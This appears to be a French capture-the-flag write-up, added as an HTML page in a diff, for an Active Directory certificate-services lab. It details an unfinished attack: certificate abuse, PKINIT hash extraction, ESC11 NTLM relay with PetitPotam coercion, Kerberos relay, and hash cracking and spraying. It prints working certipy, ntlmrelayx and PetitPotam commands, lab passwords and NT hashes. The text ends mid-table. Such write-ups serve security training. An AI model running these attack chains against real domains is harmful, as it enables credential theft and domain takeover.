@@ -1,0 +1,748 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Registrar_AD</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">fullpwn · Active Directory</div>
+    <h1>Registrar_AD<span class="hl">.</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>CTF INTER ÉCOLE 2026</strong></span>
+      <span class="meta-item">Category <strong>fullpwn / Active Directory</strong></span>
+      <span class="meta-item">Cible <strong>10.129.2.177 · DC01 · PKI / pki.asteria.htb</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Box <strong>AD CS</strong> : l'autorité de certification d'entreprise <code>PKI-CA</code> est hébergée sur
+      le contrôleur de domaine <code>DC01</code>. Le point de départ est un simple compte de domaine,
+      <code>t.hall</code>. L'objectif est de faire émettre par la CA un certificat pour une identité à laquelle
+      <code>t.hall</code> n'a pas droit, puis d'utiliser ce certificat en <strong>PKINIT</strong> pour
+      s'authentifier et compromettre le domaine. <em>Statut : non finalisé — aucun flag lu.</em>
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    Énumération AD/AD CS avec <code>t.hall</code> → la CA <code>PKI-CA</code> présente
+    <strong>ESC11</strong> (ICPR RPC sans chiffrement). Le CA reconstruit toujours sujet / SAN / SID depuis
+    l'identité authentifiée : les templates <code>User</code>, <code>EFS</code>, <code>Machine</code>,
+    <code>DomainController</code> et <code>Administrator</code> sont en schema v1 et sans
+    <em>Enrollee Supplies Subject</em>, donc pas d'ESC1.
+  </p>
+
+  <p>
+    Premier certificat <code>User</code> pour <code>t.hall</code> → <strong>PKINIT</strong> +
+    <strong>UnPAC-the-hash</strong> validés (TGT + hash NT). Puis campagne <strong>ESC11</strong> :
+    coercition de <code>DC01$</code> (PetitPotam / DFSCoerce / printerbug) et relais NTLM vers l'ICPR de la CA
+    avec le template <code>DomainController</code>. L'auto-test <code>t.hall</code> aboutit et la CA émet un
+    certificat ; le relais de <code>DC01$</code> échoue en <code>rpc_s_access_denied</code> à la validation
+    NTLM, malgré un Type3 relayé octet pour octet.
+  </p>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>Kill-chain visée : <strong>t.hall → certificat User → PKINIT/UnPAC</strong> →
+    <strong>ESC11 : relais DC01$ → certificat DomainController</strong> → <strong>PKINIT DC01$</strong> →
+    <strong>DCSync</strong> → flag. La chaîne s'arrête au relais de <code>DC01$</code>.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <p>
+    <code>nmap -sC -sV -Pn -p-</code> sur <code>10.129.2.177</code> : ports classiques de DC, IIS sur 80,
+    WinRM sur 5985, et un endpoint RPC <strong>59463</strong> qui correspond à l'interface ICPR de la CA.
+    Le port 3389 répond avec l'identité NetBIOS <code>ICA01</code> : c'est un forward RDP vers une machine
+    interne <code>192.168.100.2</code>, non routable directement.
+  </p>
+
+  <h3>Surface exposée</h3>
+
+<div class="code-block"><span class="comment"># Ports DC + IIS + WinRM + ICPR</span>
+53,88,135,139,389,445,464,593,636,3268,3269,2179,9389   <span class="comment"># DC classique</span>
+80/tcp    http        <span class="comment">&lt;-- IIS 10.0 / certsrv 403</span>
+3389/tcp  ms-wbt      <span class="comment">&lt;-- RDP -&gt; ICA01 (rdp-ntlm-info)</span>
+5985/tcp  wsman       <span class="comment">&lt;-- WinRM</span>
+59463/tcp msrpc       <span class="comment">&lt;-- ICPR PKI-CA (ncacn_ip_tcp)</span>
+
+<span class="comment"># DNS interne</span>
+DC01.pki.asteria.htb   -&gt; 192.168.100.1, 10.129.2.177
+ICA01.pki.asteria.htb  -&gt; 192.168.100.2      <span class="comment"># non routable</span></div>
+
+  <div class="callout tip">
+    <span class="callout-icon">🔎</span>
+    <span>Le nom d'hôte dans le certificat LDAPS et le <code>rdp-ntlm-info</code> donnent le domaine
+    <code>PKI</code> / <code>pki.asteria.htb</code> et les deux machines : <code>DC01</code> (Windows Server
+    2025 Datacenter) et <code>ICA01</code> (Windows Server 2022 Standard Evaluation).</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ ENUM AD / ADCS ══ -->
+  <h2 class="w1">Énumération AD &amp; AD CS</h2>
+
+  <ol class="step-list">
+    <li>LDAP/SMB avec <code>t.hall</code> : <code>Administrator</code> est le seul membre de
+        <strong>Domain Admins / Enterprise Admins / Schema Admins</strong> ; <code>t.hall</code>,
+        <code>s.grant</code> et <code>l.wilson</code> sont de simples <strong>Domain Users</strong>.</li>
+    <li><code>ICA01$</code> porte une <strong>délégation contrainte</strong>
+        (<code>msDS-AllowedToDelegateTo = HOST/DC01</code> et <code>RPCSS/DC01</code>) avec
+        <code>TRUSTED_TO_AUTH_FOR_DELEGATION</code> (UAC <code>0x1001000</code>) : un pivot idéal vers le DC,
+        mais la machine est en <code>192.168.100.2</code>.</li>
+    <li><code>DC01$</code> a déjà <strong>3 certificats publiés</strong> dans son attribut
+        <code>userCertificate</code> (template <code>DomainController</code>, IDs 2/3/5, ancienne clé CA).</li>
+    <li><code>certipy find</code> : <strong>ESC11</strong> uniquement, <code>User Specified SAN</code> désactivé,
+        web enrollment désactivé, 33 templates dont 11 activés.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># CA PKI-CA (certipy find + registre distant)</span>
+CA Name               : PKI-CA
+DNS Name              : DC01.pki.asteria.htb
+Serial                : 6C262EE231322D834C1B53B2C2F91D49
+InterfaceFlags        : 0x441   <span class="comment"># IF_ENFORCEENCRYPTICERTREQUEST (0x200) absent -&gt; ESC11</span>
+EditFlags             : 0x11014e <span class="comment"># pas de 0x40000 -&gt; pas d'ESC6</span>
+RequestDisposition    : Issue
+User Specified SAN    : Disabled
+Web Enrollment        : disabled (HTTP + HTTPS)
+[!] Vulnerabilities   : {'ESC11': 'Encryption is not enforced for ICPR (RPC) requests.'}
+
+<span class="comment"># Endpoints ICPR</span>
+ncacn_np:10.129.2.177[\pipe\cert]
+ncacn_ip_tcp:10.129.2.177[59463]</div>
+
+  <h3>Matrice d'enrôlement testée</h3>
+
+  <table class="summary-table">
+    <tr><th>Identité</th><th>Templates enrôlables</th><th>Remarque</th></tr>
+    <tr>
+      <td><code>t.hall</code></td>
+      <td><span class="badge blue">User</span> <span class="badge blue">EFS</span></td>
+      <td>Domain User ; schema v1, pas d'<em>Enrollee Supplies Subject</em></td>
+    </tr>
+    <tr>
+      <td>compte machine créé</td>
+      <td><span class="badge blue">Machine</span></td>
+      <td><code>FAKE$</code>, <code>SYNTH$</code> : enrôlement direct OK</td>
+    </tr>
+    <tr>
+      <td><code>DC01$</code></td>
+      <td><span class="badge blue">DomainController</span></td>
+      <td>PG 516 ; pas <code>Machine</code> (hors Domain Computers)</td>
+    </tr>
+  </table>
+
+  <p>
+    Les templates <code>Machine</code> et <code>User</code> sont aussi signalés comme
+    <strong>cibles ESC2/ESC3</strong>, mais aucun certificat avec l'EKU <em>Certificate Request Agent</em>
+    n'était disponible. Le CA ignore les overrides : un <code>-upn administrator</code> sur le template
+    <code>User</code> rend un certificat au nom de <code>t.hall</code> (SID <code>...-1103</code>), y compris
+    via DCOM.
+  </p>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ CERT / PKINIT ══ -->
+  <h2 class="w2">Certificat t.hall — PKINIT &amp; UnPAC</h2>
+
+  <ol class="step-list">
+    <li>Demande sur le template <code>User</code> : la CA émet un certificat au nom de <code>t.hall</code>,
+        avec SAN UPN <code>t.hall@pki.asteria.htb</code> et extension SID
+        <code>S-1-5-21-1152179935-589108180-1989892463-1103</code> (request ID 14).</li>
+    <li>Le DC a environ <strong>7 h d'avance</strong> sur l'attaquant : un shim <code>LD_PRELOAD</code>
+        (<code>FAKETIME_OFFSET=25200</code>) est utilisé pour tous les échanges Kerberos.</li>
+    <li><code>certipy auth</code> sur le PFX → <strong>TGT</strong> puis <strong>UnPAC-the-hash</strong> :
+        hash NT de <code>t.hall</code> récupéré.</li>
+    <li><code>t.hall</code> n'est pas dans <strong>Remote Management Users</strong> : WinRM sur 5985 rejette
+        ses identifiants, aucun shell utilisateur à ce stade.</li>
+  </ol>
+
+<div class="code-block">certipy req -u <span class="string">'t.hall@pki.asteria.htb'</span> -p <span class="string">'vMqRnNwP8BDB'</span> \
+  -ca PKI-CA -template User -dc-ip 10.129.2.177 \
+  -dc-host DC01.pki.asteria.htb -ns 10.129.2.177
+
+FAKETIME_OFFSET=25200 LD_PRELOAD=/tmp/faketime_shift.so \
+  certipy auth -pfx /tmp/t_User.pfx -dc-ip 10.129.2.177
+
+<span class="comment"># Résultat</span>
+[*] Got TGT
+[*] Got hash for <span class="string">'t.hall@pki.asteria.htb'</span>:
+    aad3b435b51404eeaad3b435b51404ee:12f5e8b457f635bf6facac3bcd4efe63</div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ ESC11 ══ -->
+  <h2 class="w2">ESC11 — relais NTLM vers l'ICPR</h2>
+
+  <p>
+    Le CA n'impose pas le chiffrement sur ICPR. Le relais utilise le fork impacket avec le mode
+    <code>ICPR</code>, et la coercition passe par PetitPotam (ou DFSCoerce / printerbug) pour faire
+    authentifier <code>DC01$</code> vers notre listener SMB.
+  </p>
+
+<div class="code-block"><span class="comment"># Relais NTLM -&gt; CA, template DomainController</span>
+ntlmrelayx.py -t rpc://10.129.2.177 -rpc-mode ICPR -icpr-ca-name PKI-CA \
+  --adcs --template DomainController -smb2support \
+  --no-http-server --no-wcf-server -l /tmp/relayloot -debug
+
+<span class="comment"># Coercition du compte machine du DC</span>
+PetitPotam.py -pipe efsr -u t.hall -p <span class="string">'vMqRnNwP8BDB'</span> \
+  -d pki.asteria.htb 10.10.15.153 10.129.2.177</div>
+
+  <ol class="step-list">
+    <li><strong>Auto-test réussi</strong> : en relayant <code>t.hall</code> vers la CA avec le template
+        <code>User</code>, le relais aboutit et la CA émet un certificat (request ID 28). ESC11 est
+        fonctionnel de bout en bout.</li>
+    <li><strong>Échec sur DC01$</strong> : le DC se connecte, le Type3 est relayé, mais la CA répond
+        <code>rpc_s_access_denied</code> sur le <code>DummyOp</code> (opnum 255) puis sur la vraie requête.</li>
+    <li>Le NetNTLMv2 de <code>DC01$</code> est capturé ; <code>hashcat</code> sur <code>rockyou</code> est
+        épuisé sans résultat, et un spray en ligne des 5 000 premiers mots de passe ne donne rien non plus.</li>
+    <li><code>DC01$</code> est aussi rejeté par LDAPS : le problème est côté secret machine, pas côté template.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># Trace relais DC01$</span>
+[+] ICPR stringbinding is ncacn_ip_tcp:10.129.2.177[59463]
+[*] Type3 flags=0xe2888215 user=DC01$ domain=PKI host=DC01
+[*] DummyOp exception on ncacn_ip_tcp:10.129.2.177[59463]:
+    DCERPCException() str=<span class="string">'rpc_s_access_denied'</span>
+[-] Authenticating against rpc://10.129.2.177 as PKI/DC01$ FAILED
+
+<span class="comment"># NetNTLMv2 capturé au passage</span>
+DC01$::PKI:9dab59624e6118e4:30c477c45a59dbf1f94096ed4c5b0327:0101000000000000...
+TargetName: cifs/10.10.15.153</div>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Le relais de <code>t.hall</code> et des machines « workstation trust » passe ; seuls les comptes
+    machine « server trust » (<code>DC01$</code>) échouent. Le CA, l'ACL et le template ne sont pas en cause :
+    l'échec se produit à la validation des credentials NTLM au moment de l'AUTH3.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ DIAGNOSTIC ══ -->
+  <h2 class="w3">Diagnostic du blocage DC01$</h2>
+
+  <ol class="step-list">
+    <li><strong>MIC / flags NTLM</strong> : les Type1/Type2/Type3 relayés sont octet pour octet identiques
+        entre le flux SMB et le flux DCE/ICPR (SHA-1 identiques sur trois tentatives), challenge et TargetInfo
+        identiques, MIC présent (<code>AV6 = 0x2</code>). <code>--remove-mic</code>, masques de flags et
+        NTLMv1 n'ont rien changé.</li>
+    <li><strong>Autorisation / template</strong> : le CA accorde <code>Enroll 0x200</code> à Authenticated
+        Users et <code>0xf00ff</code> explicite à <code>DC01$</code> ; le template <code>DomainController</code>
+        est ouvert aux Domain Controllers, Enterprise RODCs, Domain Admins, Enterprise Admins et
+        <code>S-1-5-9</code>. L'ACL n'est pas le blocage.</li>
+    <li><strong>Server SPN target name validation</strong> : en forçant le <code>TargetName</code> d'une
+        requête ICPR directe avec <code>t.hall</code>, seul <code>cifs/DC01.pki.asteria.htb</code> est accepté ;
+        <code>cifs/DC01</code>, <code>cifs/10.10.15.153</code>, <code>cifs/relay.pki.asteria.htb</code> et
+        <code>cifs/wrong.example</code> renvoient un <code>SessionError</code>. Un Type3 synthétique
+        « Windows » avec <code>TargetName = cifs/10.10.15.153</code> a toutefois été accepté par la CA.</li>
+    <li><strong>Désync du secret machine</strong> (verdict de l'agent de vérification indépendant) :
+        l'échec est la <strong>validation des credentials NTLM du token DC01$ à l'AUTH3</strong>. Tous les
+        tokens « server trust » (<code>PKI\DC01$</code>, <code>MEGACORP\DC$</code>) échouent, tandis que les
+        utilisateurs et machines « workstation trust » (<code>FAKE$</code>, <code>SYNTH$</code>,
+        <code>EVIL$</code>, <code>WWW$</code>) passent. Cause la plus probable : secret machine de
+        <code>DC01$</code> désynchronisé entre le LSA du DC et l'objet AD.</li>
+    <li><strong>Loopback NTLM</strong> : la reprise finale corrige le diagnostic en « relayer
+        <code>DC01$</code> vers la CA de <code>DC01</code> = loopback NTLM bloqué par LSASS », ce qui
+        expliquerait le <code>rpc_s_access_denied</code> mieux qu'un désync. L'hypothèse n'a pas pu être
+        isolée définitivement avant l'arrêt de la session.</li>
+  </ol>
+
+  <div class="callout info">
+    <span class="callout-icon">📌</span>
+    <span>Le relais ESC11 n'est pas cassé : il a été prouvé avec <code>t.hall</code>. C'est la validation
+    NTLM de <code>DC01$</code> qui bloque — couple <strong>identité DC01$ / secret machine</strong> ou
+    <strong>loopback NTLM</strong> vers sa propre CA. La parade serait de passer <code>DC01$</code> en
+    Kerberos (relais Kerberos / CVE-2025-33073) ou d'obtenir un certificat qui mappe sur <code>DC01$</code>
+    par un autre chemin.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ LATERAL ══ -->
+  <h2 class="w4">Pistes latérales</h2>
+
+  <ol class="step-list">
+    <li><strong>Comptes machine &amp; certificats Machine</strong> : le quota MAQ de <code>t.hall</code> permet
+        de créer <code>FAKE$</code>, <code>SYNTH$</code>, <code>RELAY$</code> (<code>P@ssw0rd123!</code>).
+        Un compte machine s'enrôle directement sur <code>Machine</code> et obtient un certificat ; PKINIT mappe
+        correctement sur lui-même (extension SID forte). <code>SYNTH$</code> donne le hash NT
+        <code>aad3b435b51404eeaad3b435b51404ee:5045c893625dca673ee0f9e19654f489</code>.</li>
+    <li><strong>Renommage dNSHostName</strong> : contraint par le premier label du <code>sAMAccountName</code>
+        et par le nom déjà pris par <code>DC01$</code> ; <code>msDS-AdditionalDnsHostName</code> est en
+        revanche écriture validée pour le créateur.</li>
+    <li><strong>ICA01$</strong> : UAC <code>0x1001000</code>, délégation contrainte vers
+        <code>HOST/DC01</code> et <code>RPCSS/DC01</code>. Quiconque détient <code>ICA01$</code> peut faire
+        S4U2Self + S4U2Proxy en <code>Administrator</code> vers le DC. Mais <code>ICA01</code> est en
+        <code>192.168.100.2</code>, non routable ; seul son RDP est forwardé sur
+        <code>10.129.2.177:3389</code>. Shadow Credentials sur <code>ICA01$</code> time out.</li>
+    <li><strong>Clone 10.129.2.179</strong> : un second lab partage le <strong>même SID de domaine</strong>
+        (<code>S-1-5-21-1152179935-589108180-1989892463</code>) et les <strong>mêmes certificats CA</strong>
+        (SHA-256 <code>cc2309...</code> et <code>8b4248...</code>). Un certificat <code>User</code> émis par
+        son CA est accepté en PKINIT par notre DC (TGT obtenu) : validité croisée prouvée. Le
+        <code>DC01$</code> du clone s'authentifie d'ailleurs sur notre CA
+        (<code>RELAY_SKIP_DUMMY=1</code> → <code>SUCCEED</code>), ce qui renforce l'hypothèse d'un désync
+        propre à notre <code>DC01$</code>.</li>
+    <li><strong>Relais Kerberos (CVE-2025-33073)</strong> : <code>krbrelayx</code> + <code>dnstool</code>
+        avec un nom DNS « marshallé ». Le DC se connecte en <strong>Kerberos</strong> vers
+        <code>relay.pki.asteria.htb</code> (SPN porté par notre compte <code>RELAY$</code>). Le ticket est en
+        AES256 ; le salt exact (<code>PKI.ASTERIA.HTBhostfake.pki.asteria.htb</code>) est retrouvé via
+        PA-ETYPE-INFO2 et le ticket est déchiffré. Mais <code>RELAY$</code> n'a ni
+        <code>TRUSTED_FOR_DELEGATION</code> ni <code>msDS-AllowedToDelegateTo</code> (écriture refusée à
+        <code>t.hall</code>), donc pas de ccache <code>DC01$</code> exploitable pour DCSync.</li>
+    <li><strong>ESC15/EKUwu, on-behalf-of ESC3, Shadow Credentials sur DC01$</strong> : testés. Le CA rejette
+        l'on-behalf-of en <code>CERT_E_WRONG_USAGE 0x800b0110</code> (contrôle d'EKU imbriquée sur toute la
+        chaîne), et <code>t.hall</code> n'a pas <code>GenericWrite</code> sur <code>DC01$</code>.</li>
+  </ol>
+
+<div class="code-block"><span class="comment"># PKINIT d'un compte machine contrôlé (preuve du mapping fort)</span>
+certipy auth -pfx synth.pfx -dc-ip 10.129.2.177
+[*] Got TGT
+[*] Got hash for <span class="string">'synth$@pki.asteria.htb'</span>:
+    aad3b435b51404eeaad3b435b51404ee:5045c893625dca673ee0f9e19654f489
+
+<span class="comment"># Relais Kerberos -&gt; ticket AES256 déchiffré, mais pas de délégation sur RELAY$</span>
+service = cifs/relay.pki.asteria.htb
+salt    = PKI.ASTERIA.HTBhostfake.pki.asteria.htb
+Ticket decrypt OK  <span class="comment"># -&gt; pas de TRUSTED_FOR_DELEGATION / AllowedToDelegateTo</span></div>
+
+  <!-- ══ FLAG STATUS ══ -->
+  <div class="flag-box">
+    <div class="flag-label">◐ Statut — challenge non finalisé</div>
+    <div class="flag-value">Aucun flag lu <span class="word">(user / root)</span></div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé de la kill-chain</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Accès initial</td>
+      <td><span class="badge blue">t.hall / vMqRnNwP8BDB</span></td>
+      <td>Domain User — LDAP/SMB/Kerberos OK</td>
+    </tr>
+    <tr>
+      <td>Certificat</td>
+      <td><span class="badge blue">certipy req — template User</span></td>
+      <td>Certificat <code>t.hall</code> (request 14)</td>
+    </tr>
+    <tr>
+      <td>PKINIT / UnPAC</td>
+      <td><span class="badge green">certipy auth + shim horloge</span></td>
+      <td>TGT + hash NT de <code>t.hall</code></td>
+    </tr>
+    <tr>
+      <td>ESC11 — auto-test</td>
+      <td><span class="badge green">ntlmrelayx ICPR (t.hall)</span></td>
+      <td>Certificat émis (request 28)</td>
+    </tr>
+    <tr>
+      <td>ESC11 — DC01$</td>
+      <td><span class="badge red">relais NTLM + coercition</span></td>
+      <td><code>rpc_s_access_denied</code> à l'AUTH3</td>
+    </tr>
+    <tr>
+      <td>Pistes latérales</td>
+      <td><span class="badge blue">machines / ICA01 / clone / Kerberos relay</span></td>
+      <td>Cartographiées, non conclusives</td>
+    </tr>
+    <tr>
+      <td>DCSync / flag</td>
+      <td><span class="badge red">non atteint</span></td>
+      <td>Aucun flag lu</td>
+    </tr>
+  </table>
+
+  <!-- ══ FLAGS ══ -->
+  <h2 class="intro">Flags</h2>
+
+  <table class="summary-table">
+    <tr><th>Flag</th><th>Valeur</th><th>Vecteur</th></tr>
+    <tr>
+      <td><span class="badge green">user.txt</span></td>
+      <td><span class="badge red">non obtenu</span></td>
+      <td>Pas de shell utilisateur (<code>t.hall</code> hors Remote Management Users)</td>
+    </tr>
+    <tr>
+      <td><span class="badge red">root.txt</span></td>
+      <td><span class="badge red">non obtenu</span></td>
+      <td>Relais ESC11 de <code>DC01$</code> bloqué → DCSync non exécuté</td>
+    </tr>
+  </table>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Commandes &amp; fichiers clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Élément</th><th>Rôle</th></tr>
+    <tr><td><code>certipy find -vulnerable</code></td><td>Cartographie CA/templates : flag ESC11, SAN désactivé, web enrollment désactivé, 33 templates.</td></tr>
